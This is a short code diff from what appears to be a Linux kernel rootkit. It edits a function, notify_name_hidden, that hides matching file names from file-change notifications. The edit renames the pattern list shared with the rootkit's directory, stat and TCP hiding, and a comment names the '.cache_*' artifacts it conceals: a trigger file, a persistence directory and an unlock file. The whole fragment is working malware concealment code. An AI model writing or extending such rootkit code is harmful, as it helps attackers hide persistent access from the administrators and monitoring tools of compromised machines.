@@ -45,13 +45,13 @@ static notrace bool notify_name_hidden(const char *name)
     if (!name)
         return false;
 
-    /* Match the same hidden_patterns used by directory/stat/TCP hiding. */
-    for (i = 0; hidden_patterns[i]; i++) {
-        if (strstr(name, hidden_patterns[i]))
+    /* Match the same nch_patterns used by directory/stat/TCP hiding. */
+    for (i = 0; nch_patterns[i]; i++) {
+        if (strstr(name, nch_patterns[i]))
             return true;
     }
 
-    /* Artifact files not covered by hidden_patterns: trigger tmpfile
+    /* Artifact files not covered by nch_patterns: trigger tmpfile
      * (.cache_ld), persistence dir (.cache_sys), unlock (.cache_unlock).
      * Prefix-match covers all .cache_* artifacts the rootkit creates. */
     if (name[0] == '.' && strncmp(name + 1, "cache_", 6) == 0)
